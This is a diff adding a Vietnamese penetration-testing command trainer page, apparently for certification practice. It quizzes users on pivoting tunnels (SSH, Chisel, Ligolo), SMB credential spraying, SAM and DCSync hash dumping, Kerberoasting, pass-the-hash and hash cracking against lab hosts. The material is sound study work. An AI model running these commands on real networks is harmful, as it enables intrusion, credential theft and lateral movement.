+{id:3, cat:'pivot', title:'SSH -D: SOCKS5 proxy scan toàn subnet',
+ desc:`<b>Topology:</b> Kali ──SSH──▶ PIVOT <code>10.10.10.10</code> → scan <code>192.168.1.0/24</code><br><br>
+<table class="ann">
+<tr><th>Vị trí</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>SOCKS_PORT</code></td><td>1080</td><td>Port SOCKS5 mở trên Kali — tự chọn</td></tr>
+<tr><td><code>USER</code></td><td>student</td><td>User SSH trên PIVOT</td></tr>
+<tr><td><code>PIVOT_IP</code></td><td>10.10.10.10</td><td>IP PIVOT</td></tr>
+</table>
+<div class="tip">✅ Sau đó proxychains.conf: <code>socks5 127.0.0.1 1080</code> → proxychains nmap/netexec...</div>
+<div class="warn">⚠️ -D khác -L: -D cho scan toàn mạng, -L chỉ forward 1 port cụ thể</div>`,
+ cmd: makeCmd(`ssh -D {1080|port SOCKS5 tại Kali|free} {student|user PIVOT}@{10.10.10.10|IP PIVOT}`)
+},
+
+{id:4, cat:'pivot', title:'SSH -R: TARGET gọi ngược về Kali',
+ desc:`Dùng khi TARGET <b>không reach</b> được Kali trực tiếp. TARGET chủ động SSH về Kali.<br><br>
+<table class="ann">
+<tr><th>Vị trí</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>KALI_PORT</code></td><td>4444</td><td>Port Kali lắng nghe shell — tự chọn</td></tr>
+<tr><td><code>127.0.0.1</code></td><td>127.0.0.1</td><td>Localhost trên TARGET (cố định)</td></tr>
+<tr><td><code>SHELL_PORT</code></td><td>4444</td><td>Port nhận shell tại Kali (thường cùng KALI_PORT)</td></tr>
+<tr><td><code>USER</code></td><td>kali</td><td>User SSH trên Kali</td></tr>
+<tr><td><code>KALI_IP</code></td><td>10.10.10.5</td><td>IP Kali — TARGET SSH đến đây</td></tr>
+</table>
+<div class="warn">⚠️ Lệnh chạy TRÊN TARGET. Kali cần SSH server đang chạy: <code>sudo service ssh start</code></div>`,
+ cmd: makeCmd(`ssh -R {4444|port nhận trên Kali}:{127.0.0.1|localhost TARGET}:{4444|shell port} {kali|user SSH trên Kali}@{10.10.10.5|IP Kali}`)
+},
+
+{id:5, cat:'pivot', title:'Chisel server (Kali) — chờ PIVOT',
+ desc:`Kali khởi động Chisel server <b>trước</b>. PIVOT sẽ kết nối về đây.<br><br>
+<table class="ann">
+<tr><th>Flag</th><th>Giá trị</th><th>Giải thích</th></tr>
+<tr><td><code>-p PORT</code></td><td>8989</td><td>Port Chisel server — tự chọn, nhớ để báo PIVOT</td></tr>
+<tr><td><code>--reverse</code></td><td>bắt buộc</td><td>Cho phép PIVOT tạo reverse tunnel về Kali</td></tr>
+<tr><td><code>--socks5</code></td><td>bắt buộc</td><td>Enable SOCKS5 proxy (cần cho R:xxx:socks phía client)</td></tr>
+</table>
+<div class="tip">✅ Khi PIVOT kết nối: "session#1 Connected" hiện trong console</div>`,
+ cmd: makeCmd(`./chisel server {-p 8989|port server|free} {--reverse|cho phép reverse tunnel} {--socks5|enable SOCKS5}`)
+},
+
+{id:6, cat:'pivot', title:'Chisel client Linux — tạo SOCKS5 Kali:1080',
+ desc:`PIVOT Linux kết nối về Chisel server trên Kali.<br><br>
+<table class="ann">
+<tr><th>Phần lệnh</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>SERVER_IP</code></td><td>10.10.10.5</td><td>IP Kali</td></tr>
+<tr><td><code>SERVER_PORT</code></td><td>8989</td><td>Port Chisel server trên Kali</td></tr>
+<tr><td><code>R</code></td><td>R</td><td>Reverse — PIVOT kết nối về, không phải Kali pull</td></tr>
+<tr><td><code>1080</code></td><td>1080</td><td>Port SOCKS5 được tạo TẠI KALI — tự chọn</td></tr>
+<tr><td><code>socks</code></td><td>socks</td><td>Loại tunnel = SOCKS5 proxy</td></tr>
+</table>
+<div class="tip">✅ Sau khi chạy: proxychains.conf cần <code>socks5 127.0.0.1 1080</code></div>`,
+ cmd: makeCmd(`/tmp/chisel client {10.10.10.5|IP Kali}:{8989|port Chisel server} {R:1080:socks|R=reverse, 1080=port tại Kali, socks=SOCKS5}`)
+},
+
+{id:7, cat:'pivot', title:'Chisel client Windows — tạo SOCKS5',
+ desc:`PIVOT Windows kết nối về Chisel server trên Kali.<br><br>
+<div class="warn">⚠️ Phải upload chisel.exe lên PIVOT trước (C:\\temp\\chisel.exe)</div>
+<div class="tip">R:1080:socks = R(everse) : port tạo tại Kali : loại tunnel</div>`,
+ cmd: makeCmd(`C:\\temp\\chisel.exe client {10.10.10.5|IP Kali}:{8989|port server} {R:1080:socks|R=reverse, 1080=port Kali, socks=proxy}`)
+},
+
+{id:8, cat:'pivot', title:'Chisel 2-hop — PIVOT1 chạy server',
+ desc:`Layer 2: PIVOT1 vừa là client (layer 1) vừa là server (để PIVOT2 kết nối vào).<br><br>
+<table class="ann">
+<tr><th>Flag</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>-p PORT</code></td><td>9999</td><td>Port khác với layer 1 (8989) để không conflict</td></tr>
+<tr><td><code>--host 0.0.0.0</code></td><td>bắt buộc!</td><td class="w">⚠️ Phải có! Mặc định chỉ listen 127.0.0.1 — PIVOT2 không kết nối được</td></tr>
+</table>`,
+ cmd: makeCmd(`/tmp/chisel server {-p 9999|port khác layer 1} {--reverse|allow reverse} {--socks5|SOCKS5} {--host 0.0.0.0|listen all interfaces — BẮT BUỘC!}`)
+},
+
+{id:9, cat:'pivot', title:'Chisel 2-hop — PIVOT2 kết nối về PIVOT1',
+ desc:`PIVOT2 (Windows) kết nối về Chisel server chạy trên PIVOT1.<br><br>
+<table class="ann">
+<tr><th>Phần</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>SERVER_IP</code></td><td>192.168.1.10</td><td class="w">⚠️ IP eth1 của PIVOT1 (không phải IP eth0 của Kali!)</td></tr>
+<tr><td><code>SERVER_PORT</code></td><td>9999</td><td>Port Chisel server PIVOT1 (layer 2)</td></tr>
+<tr><td><code>R:1081:socks</code></td><td>R:1081:socks</td><td>SOCKS5 tại Kali port 1081 (khác 1080 layer 1!)</td></tr>
+</table>
+<div class="tip">✅ proxychains.conf: thêm dòng <code>socks5 127.0.0.1 1081</code> (giữ cả dòng 1080)</div>`,
+ cmd: makeCmd(`C:\\temp\\chisel.exe client {192.168.1.10|IP eth1 PIVOT1 — không phải Kali!}:{9999|port server PIVOT1} {R:1081:socks|SOCKS5 tại Kali port 1081}`)
+},
+
+{id:10, cat:'pivot', title:'Chisel — Forward port cụ thể (không cần proxychains)',
+ desc:`Thay vì SOCKS, forward thẳng 1 port nội bộ về localhost Kali.<br><br>
+<table class="ann">
+<tr><th>Format</th><th>Ý nghĩa</th></tr>
+<tr><td><code>R:KALI_PORT:INTERNAL_IP:INTERNAL_PORT</code></td><td>Mở KALI_PORT → forward đến INTERNAL_IP:INTERNAL_PORT</td></tr>
+</table>
+<div class="tip">✅ Sau khi chạy: <code>evil-winrm -i 127.0.0.1</code> → thực ra kết nối 192.168.1.20:5985</div>`,
+ cmd: makeCmd(`/tmp/chisel client 10.10.10.5:8989 {R:5985:192.168.1.20:5985|R:KaliPort:TargetIP:TargetPort}`)
+},
+
+{id:11, cat:'pivot', title:'Ligolo — setup TUN interface (1 lần)',
+ desc:`Chạy 1 lần duy nhất trên Kali để tạo TUN interface cho Ligolo-ng.<br><br>
+<table class="ann">
+<tr><th>Phần</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>USER</code></td><td>$(whoami)</td><td>User hiện tại (không hardcode)</td></tr>
+<tr><td><code>NAME</code></td><td>ligolo</td><td>Tên interface tự đặt (phải đúng tên này ở lệnh sau)</td></tr>
+</table>
+<div class="warn">⚠️ Cần sudo. Sau khi tạo: <code>sudo ip link set ligolo up</code></div>`,
+ cmd: makeCmd(`sudo ip tuntap add user {$(whoami)|user hiện tại} mode tun {ligolo|tên interface}`)
+},
+
+{id:12, cat:'pivot', title:'Ligolo — start proxy server',
+ desc:`Kali khởi động Ligolo-ng proxy. PIVOT sẽ kết nối về đây.<br><br>
+<table class="ann">
+<tr><th>Flag</th><th>Giải thích</th></tr>
+<tr><td><code>-selfcert</code></td><td>Tự tạo TLS cert (không cần mua cert)</td></tr>
+<tr><td><code>-laddr 0.0.0.0:443</code></td><td>Lắng nghe tất cả interface, port 443 (trông như HTTPS traffic)</td></tr>
+</table>
+<div class="tip">✅ Sau khi chạy, một cửa sổ console hiện ra → đây là nơi nhập lệnh session/ifconfig/start</div>`,
+ cmd: makeCmd(`sudo ./proxy {-selfcert|tự tạo TLS cert — không cần file} {-laddr 0.0.0.0:443|lắng nghe tất cả, port 443}`)
+},
+
+{id:13, cat:'pivot', title:'Ligolo — agent kết nối về Kali',
+ desc:`Chạy trên PIVOT. Agent kết nối về Kali proxy.<br><br>
+<table class="ann">
+<tr><th>Flag</th><th>Giải thích</th></tr>
+<tr><td><code>-connect IP:PORT</code></td><td>IP:port của Kali proxy</td></tr>
+<tr><td><code>-ignore-cert</code></td><td class="w">⚠️ BẮT BUỘC khi dùng -selfcert — không có sẽ lỗi TLS verify</td></tr>
+</table>`,
+ cmd: makeCmd(`./agent {-connect 10.10.10.5:443|địa chỉ Kali proxy} {-ignore-cert|BẮT BUỘC với -selfcert}`)
+},
+
+{id:14, cat:'pivot', title:'Ligolo — thêm route sau khi start',
+ desc:`Sau khi <code>start</code> trong console, Kali có thể route traffic về subnet PIVOT.<br><br>
+<table class="ann">
+<tr><th>Phần</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>SUBNET</code></td><td>192.168.1.0/24</td><td>Subnet PIVOT thấy được (lấy từ <code>ifconfig</code> trong console)</td></tr>
+<tr><td><code>INTERFACE</code></td><td>ligolo</td><td>Tên TUN interface tạo ở bước 1</td></tr>
+</table>
+<div class="tip">✅ Sau khi route xong: <code>nmap -sS 192.168.1.20</code> thẳng từ Kali — không cần proxychains!</div>`,
+ cmd: makeCmd(`sudo ip route add {192.168.1.0/24|subnet PIVOT thấy được} dev {ligolo|tên TUN interface}`)
+},
+
+// ─────────────────────────────────────
+// SMB
+// ─────────────────────────────────────
+{id:15, cat:'smb', title:'smbclient -L: liệt kê shares anonymous',
+ desc:`Target = <code>192.168.1.20</code>. Thử null session (anonymous), không cần password.<br>
+<div class="tip">✅ <code>-N</code> = no password / null session</div>`,
+ cmd: makeCmd(`smbclient -L //{192.168.1.20|IP Target} {-N|no password / null session}`)
+},
+{id:16, cat:'smb', title:'smbclient: kết nối share với creds',
+ desc:`Target = <code>192.168.1.20</code>, share = <code>Backup</code>. Creds: <code>john / Welcome1</code>.`,
+ cmd: makeCmd(`smbclient //{192.168.1.20|IP Target}/{Backup|tên share} {-U john%Welcome1|-U user%pass}`)
+},
+{id:17, cat:'smb', title:'smbmap: check quyền truy cập share',
+ desc:`Xem chi tiết permissions (READ/WRITE) của tất cả shares.`,
+ cmd: makeCmd(`smbmap {-H 192.168.1.20|IP Target} {-u john|username} {-p Welcome1|password}`)
+},
+{id:18, cat:'smb', title:'netexec: spray creds lên subnet',
+ desc:`Spray 1 creds lên toàn subnet. <code>--continue-on-success</code> để không dừng khi tìm thấy.`,
+ cmd: makeCmd(`netexec smb {192.168.1.0/24|subnet} {-u Administrator|username} {-p Password123|password} {--continue-on-success|tiếp tục kể cả khi tìm thấy}`)
+},
+{id:19, cat:'smb', title:'netexec Pwn3d! → dump SAM',
+ desc:`Sau khi có <b>(Pwn3d!)</b>, dump local password hashes từ SAM.`,
+ cmd: makeCmd(`netexec smb {192.168.1.20|IP Target} {-u Administrator|username} {-p Password123|password} {--sam|dump SAM database}`)
+},
+
+// ─────────────────────────────────────
+// FTP
+// ─────────────────────────────────────
+{id:20, cat:'ftp', title:'FTP: Anonymous login',
+ desc:`Thử anonymous login. user: <code>anonymous</code>, pass: (Enter).<br>
+<div class="tip">✅ "230 Login successful" = thành công!</div>`,
+ cmd: makeCmd(`ftp {10.10.10.10|IP Target}`)
+},
+{id:21, cat:'ftp', title:'FTP: Binary mode + download',
+ desc:`<b>BẮT BUỘC</b> đổi sang binary mode trước khi tải file nhị phân (exe, zip, php).<br>
+<div class="warn">⚠️ Nếu không binary mode: file tải về sẽ corrupt và không chạy được!</div>`,
+ cmd: makeCmd(`ftp> {binary|đổi sang binary mode — BẮT BUỘC cho exe/zip/php!}
+ftp> {get backup.exe|tải file về Kali}`)
+},
+
+// ─────────────────────────────────────
+// CRACK
+// ─────────────────────────────────────
+{id:22, cat:'crack', title:'hashcat: crack NTLM hash',
+ desc:`File <code>ntlm.txt</code> chứa NTLM hash (32 hex chars). Mode 1000.`,
+ cmd: makeCmd(`hashcat {-m 1000|mode NTLM — Windows} {ntlm.txt|file chứa hash} {rockyou.txt|wordlist|flag}`)
+},
+{id:23, cat:'crack', title:'hashcat: crack Kerberoast TGS',
+ desc:`Hash có prefix <code>$krb5tgs$23$...</code>. Mode 13100 (KHÔNG phải 18200!).`,
+ cmd: makeCmd(`hashcat {-m 13100|mode Kerberoast TGS} kerb.txt rockyou.txt`)
+},
+{id:24, cat:'crack', title:'hashcat: crack AS-REP Roast',
+ desc:`Hash có prefix <code>$krb5asrep$23$...</code>. Mode 18200 (KHÔNG phải 13100!).`,
+ cmd: makeCmd(`hashcat {-m 18200|mode AS-REP — KHÔNG phải 13100!} asrep.txt rockyou.txt`)
+},
+{id:25, cat:'crack', title:'john: extract hash SSH key + crack',
+ desc:`Tìm được <code>id_rsa</code> có passphrase. Extract hash rồi crack.`,
+ cmd: makeCmd(`{ssh2john|tool extract hash từ SSH key} id_rsa {> id_rsa.hash|redirect output|flag}
+john {--wordlist=rockyou.txt|wordlist|flag} id_rsa.hash`)
+},
+{id:26, cat:'crack', title:'keepass2john + crack KeePass',
+ desc:`File <code>database.kdbx</code>. Extract hash rồi crack với john.`,
+ cmd: makeCmd(`keepass2john database.kdbx {> keepass.hash|save hash|flag}
+john {--wordlist=rockyou.txt|wordlist|flag} keepass.hash`)
+},
+{id:27, cat:'crack', title:'hashcat: thêm rules khi không crack được',
+ desc:`Thêm rules để tạo biến thể (Password1, p@ssword...). Thường dùng <code>best64.rule</code>.`,
+ cmd: makeCmd(`hashcat -m 1000 ntlm.txt rockyou.txt {-r /usr/share/hashcat/rules/best64.rule|rules file|flag}`)
+},
+
+// ─────────────────────────────────────
+// AD
+// ─────────────────────────────────────
+{id:28, cat:'ad', title:'impacket: Kerberoast — lấy TGS hash',
+ desc:`Domain: <code>corp.local</code>, DC: <code>172.16.1.5</code>. Creds: <code>john / Welcome1</code>.`,
+ cmd: makeCmd(`impacket-GetUserSPNs {corp.local/john:Welcome1|DOMAIN/user:pass} {-dc-ip 172.16.1.5|IP DC} {-request|lấy hash luôn} {-outputfile kerb.txt|lưu ra file|flag}`)
+},
+{id:29, cat:'ad', title:'impacket: AS-REP Roast (không cần creds)',
+ desc:`Tìm user không cần pre-auth. Có file <code>users.txt</code>.`,
+ cmd: makeCmd(`impacket-GetNPUsers {corp.local/|DOMAIN/ — không cần user:pass} {-dc-ip 172.16.1.5|IP DC} {-no-pass|không cần password} {-usersfile users.txt|danh sách users} {-format hashcat|output format} {-outputfile asrep.txt|lưu kết quả|flag}`)
+},
+{id:30, cat:'ad', title:'BloodHound: thu thập dữ liệu AD',
+ desc:`Domain: <code>corp.local</code>, DC: <code>172.16.1.5</code>. Creds: <code>john / Welcome1</code>.`,
+ cmd: makeCmd(`bloodhound-python {-u john|username} {-p Welcome1|password} {-ns 172.16.1.5|nameserver = IP DC} {-d corp.local|domain} {-c All|thu thập tất cả: Users, Groups, ACLs, GPOs}`)
+},
+{id:31, cat:'ad', title:'evil-winrm: Pass-the-Hash (không cần crack)',
+ desc:`Có NTLM hash của Administrator. Không cần crack — dùng thẳng hash!`,
+ cmd: makeCmd(`evil-winrm {-i 192.168.1.20|IP Target} {-u Administrator|username} {-H 8846f7eaee8fb117ad06bdd830b7586c|-H = Hash (thay cho -p password)}`)
+},
+{id:32, cat:'ad', title:'secretsdump: DCSync dump tất cả hash',
+ desc:`DC = <code>172.16.1.5</code>. Creds: <code>Administrator / Password123</code>. Dump tất cả NTLM hashes.`,
+ cmd: makeCmd(`impacket-secretsdump {corp.local/Administrator:Password123|DOMAIN/user:pass}@{172.16.1.5|IP DC}`)
+},
+
+// ─────────────────────────────────────
+// ENUM
+// ─────────────────────────────────────
+{id:33, cat:'enum', title:'nmap: full scan nhanh',
+ desc:`Target = <code>10.10.10.10</code>. Scan tất cả ports, detect version.`,
+ cmd: makeCmd(`nmap {-p-|tất cả 65535 ports} {--min-rate 5000|tốc độ tối thiểu|flag} {-sV|detect version} {-sC|default scripts} {-Pn|skip ping — target có thể không reply ICMP} 10.10.10.10 {-oN scan.txt|lưu output|flag}`)
+},
+{id:34, cat:'enum', title:'gobuster: directory bruteforce',
+ desc:`Target = <code>http://10.10.10.10</code>. Tìm directories và files .php .txt .html .bak.`,
+ cmd: makeCmd(`gobuster dir {-u http://10.10.10.10|URL target} {-w /usr/share/wordlists/dirb/common.txt|wordlist|flag} {-x php,txt,html,bak|extensions thêm} {-t 20|số threads|free}`)
+},
+{id:35, cat:'enum', title:'ldapsearch: anonymous LDAP → tìm pass',
+ desc:`DC = <code>172.16.1.5</code>, domain = <code>corp.local</code>. Tìm password trong <code>description</code> field.`,
+ cmd: makeCmd(`ldapsearch {-x|simple/anonymous auth} {-H ldap://172.16.1.5|LDAP server} {-b "DC=corp,DC=local"|base DN} "(objectClass=person)" | grep {-i "description\\|pass"|tìm field chứa pass}`)
+},
+];
+
+// ════════════════════════════════════════════════════════
+// RECON LOGIC
+// ════════════════════════════════════════════════════════
+let selPorts = new Set();
+
+function initPorts() {
+  const c = document.getElementById('port-checks');
+  PORTS.forEach(p => {
+    const d = document.createElement('div'); d.className='pc'; d.dataset.id=p.id;
+    d.innerHTML=`<input type="checkbox" id="pc${p.id}"><label for="pc${p.id}">${p.icon} ${p.label}</label>`;
+    d.onclick=e=>{ if(e.target.tagName==='INPUT') return; d.querySelector('input').click(); };
+    d.querySelector('input').onchange=function(){ if(this.checked){selPorts.add(p.id);d.classList.add('checked');}else{selPorts.delete(p.id);d.classList.remove('checked');} };
+    c.appendChild(d);
+  });
+}
+
+function parseNmap() {
+  const txt = document.getElementById('nmap-paste').value;
+  const re = /(\d+)\/tcp\s+open/gi; let m; const found=new Set();
+  while((m=re.exec(txt))!==null) found.add(m[1]);
+  document.querySelectorAll('.pc input').forEach(inp=>{
+    const pid=inp.closest('.pc').dataset.id;
+    if(found.has(pid)){ inp.checked=true; selPorts.add(pid); inp.closest('.pc').classList.add('checked'); }
+  });
+  if(found.size>0) generate();
+  else document.getElementById('r-result').innerHTML='<p style="color:#f78166">Không tìm thấy port nào. Format: "80/tcp   open  http"</p>';
+}
+
+function generate() {
+  const ip = document.getElementById('r-ip').value.trim()||'TARGET_IP';
+  if(!selPorts.size){ document.getElementById('r-result').innerHTML='<p style="color:#f78166">Chưa chọn port nào!</p>'; return; }
+  let html=''; let found=false;
+  [...selPorts].sort((a,b)=>+a-+b).forEach(pid=>{
+    const def=NEXT[pid]; if(!def) return; found=true;
+    html+=`<div class="r-title">${def.title}</div>`;
+    def.steps.forEach(step=>{
+      const esc=step.replace(/{IP}/g,ip).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+      html+=`<div style="position:relative"><pre>${esc}</pre><button class="cpy-btn" onclick="copyPre(this)">copy</button></div>`;
+    });
+  });
+  if(!found) html='<p style="color:#8b949e">Chưa có data cho ports đã chọn.</p>';
+  document.getElementById('r-result').innerHTML=html;
+}
+
+function copyPre(btn) {
+  navigator.clipboard.writeText(btn.previousElementSibling.textContent).then(()=>{ btn.textContent='✓'; setTimeout(()=>btn.textContent='copy',1200); });
+}
+
+// ════════════════════════════════════════════════════════
+// TRAINER LOGIC
+// ════════════════════════════════════════════════════════
+let curSC=null, mode='practice', activeCat='all';
+
+function initTrainer() {
+  const cf=document.getElementById('cf-row');
+  const makeBtn=(cat,label)=>{
+    const b=document.createElement('button'); b.className='cf-btn'+(cat==='all'?' on':'');
+    b.dataset.cat=cat; b.textContent=label;
+    b.onclick=()=>{ activeCat=cat; document.querySelectorAll('.cf-btn').forEach(x=>x.classList.toggle('on',x.dataset.cat===cat)); renderList(); };
+    cf.appendChild(b);
+  };
+  makeBtn('all','🔍 All');
+  Object.entries(CATS).forEach(([k,v])=>makeBtn(k,v));
+  renderList();
+}
+
+function renderList() {
+  const list=document.getElementById('sc-list'); list.innerHTML='';
+  const filtered=activeCat==='all'?SC:SC.filter(s=>s.cat===activeCat);
+  filtered.forEach(sc=>{
+    const d=document.createElement('div');
+    d.className='sc-item'+(curSC?.id===sc.id?' on':'');
+    const badge=sc.type==='output'?'<span class="output-badge">OUTPUT</span>':'';
+    d.innerHTML=`<div class="cat">${CATS[sc.cat]||sc.cat}</div><div class="title">${sc.title}${badge}</div>`;
+    d.onclick=()=>loadSC(sc);
+    list.appendChild(d);
+  });
+}
+
+function loadSC(sc) {
+  curSC=sc; renderList();
+  const tp=document.getElementById('tp');
+  tp.innerHTML=`
+    <div class="sc-header">
+      <span class="sc-cat-tag">${CATS[sc.cat]||sc.cat} · #${sc.id}</span>
+      <div class="mode-row">
+        <button class="mbtn ${mode==='practice'?'on':''}" onclick="setMode('practice')">✍️ Luyện tập</button>
+        <button class="mbtn ${mode==='show'?'on':''}" onclick="setMode('show')">👁️ Xem đáp án</button>
+      </div>
+    </div>
+    ${sc.type==='output'?`<div class="out-label">📟 Terminal Output:</div><div class="terminal-out">${sc.output}</div>`:''}
+    <div class="sc-desc">${sc.desc}</div>
+    <div class="cmd-wrap" id="cw"></div>
+    <div class="btn-row" id="br"></div>
+    <div class="fb" id="fb"></div>
+    <div class="full-ans" id="fa"></div>
+  `;
+  renderFill();
+}
+
+function setMode(m) {
+  mode=m;
+  document.querySelectorAll('.mbtn').forEach(b=>b.classList.toggle('on',
+    (m==='practice'&&b.textContent.includes('Luyện'))||(m==='show'&&b.textContent.includes('Xem'))));
+  renderFill();
+}
+
+function renderFill() {
+  if(!curSC) return;
+  const sc=curSC, cw=document.getElementById('cw'), br=document.getElementById('br');
+  const fb=document.getElementById('fb'), fa=document.getElementById('fa');
+  fb.style.display='none'; fb.className='fb'; fa.style.display='none';
+
+  if(mode==='show') {
+    let h=''; sc.cmd.forEach(p=>{ h+=p.blank?`<span style="color:#ffa657;font-weight:bold">${esc(p.answer)}</span>`:esc(p.text); });
+    cw.innerHTML=h;
+    br.innerHTML=`<button class="btn b-next" onclick="nextRnd()">▶ Scenario tiếp theo</button>`;
+  } else {
+    let h='';
+    sc.cmd.forEach((p,i)=>{
+      if(!p.blank){ h+=`<span class="sp">${esc(p.text)}</span>`; }
+      else {
+        const w=Math.max(55, p.answer.length*9+10);
+        const isFree=p.type==='free'||p.type==='any';
+        h+=`<span class="blank"><input type="text" id="b${i}" data-answer="${ea(p.answer)}" data-type="${p.type}" data-hint="${ea(p.hint)}" data-accepts='${JSON.stringify(p.accepts)}' style="width:${w}px" class="${isFree?'free-type':''}" autocomplete="off" spellcheck="false" onkeydown="if(event.key==='Enter')checkAll()"><span class="hint-pop">${esc(p.hint)}${isFree?' <i>(tự điền)</i>':''}</span></span>`;
+      }
+    });
+    cw.innerHTML=h;
+    br.innerHTML=`
+      <button class="btn b-check" onclick="checkAll()">✅ Kiểm tra</button>
+      <button class="btn b-ans" onclick="showFull()">💡 Đáp án</button>
+      <button class="btn b-rst" onclick="resetBlanks()">↺ Reset</button>
+      <button class="btn b-next" onclick="nextRnd()">▶ Tiếp</button>`;
+    setTimeout(()=>{ const f=cw.querySelector('input'); if(f)f.focus(); },50);
+  }
+}
+
+function checkAll() {
+  const inputs=[...document.querySelectorAll('#cw input')];
+  let wrong=[], ok=0;
+  inputs.forEach(inp=>{
+    const p={answer:inp.dataset.answer, type:inp.dataset.type, accepts:JSON.parse(inp.dataset.accepts||'[]')};
+    if(isOK(inp.value, p)){ inp.className='ok'; ok++; }
+    else { inp.className='err'; wrong.push({hint:inp.dataset.hint, ans:inp.dataset.answer}); }
+  });
+  const fb=document.getElementById('fb');
+  if(!wrong.length){
+    fb.className='fb ok'; fb.textContent=`✅ Chính xác! Tất cả ${inputs.length} ô đúng.`;
+  } else {
+    fb.className='fb err';
+    const lines=wrong.map(w=>`<b>${esc(w.hint)}</b>: đáp án là <code>${esc(w.ans)}</code>`).join('<br>');
+    fb.innerHTML=`❌ ${wrong.length}/${inputs.length} ô sai:<br>${lines}`;
+  }
+}
+
+function showFull() {
+  const sc=curSC;
+  const text=sc.cmd.map(p=>p.blank?p.answer:p.text).join('');
+  const fa=document.getElementById('fa'); fa.textContent=text; fa.style.display='block';
+  document.querySelectorAll('#cw input').forEach(inp=>{ inp.value=inp.dataset.answer; inp.className='ok'; });
+}
+
+function resetBlanks() {
+  document.querySelectorAll('#cw input').forEach(inp=>{ inp.value=''; inp.className=inp.classList.contains('free-type')?'free-type':''; });
+  const fb=document.getElementById('fb'); fb.style.display='none'; fb.className='fb';
+  document.getElementById('fa').style.display='none';
+  setTimeout(()=>{ const f=document.querySelector('#cw input'); if(f)f.focus(); },50);
+}
+
+function nextRnd() {
+  const pool=activeCat==='all'?SC:SC.filter(s=>s.cat===activeCat);
+  const others=pool.filter(s=>s.id!==curSC?.id);
+  if(!others.length) return;
+  loadSC(others[Math.floor(Math.random()*others.length)]);
+}
+
+function esc(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/\n/g,'<br>'); }
+function ea(s){ return String(s).replace(/"/g,'&quot;').replace(/'/g,'&#39;'); }
+
+// ════════════════════════════════════════════════════════
+// TABS
+// ════════════════════════════════════════════════════════
+function showTab(name, el) {
+  document.querySelectorAll('.pane').forEach(p=>p.classList.remove('active'));
+  document.querySelectorAll('.tab').forEach(t=>t.classList.remove('active'));
+  document.getElementById('pane-'+name).classList.add('active');
+  el.classList.add('active');
+}
+
+initPorts();
+initTrainer();
+</script>
+</body>
+</html>
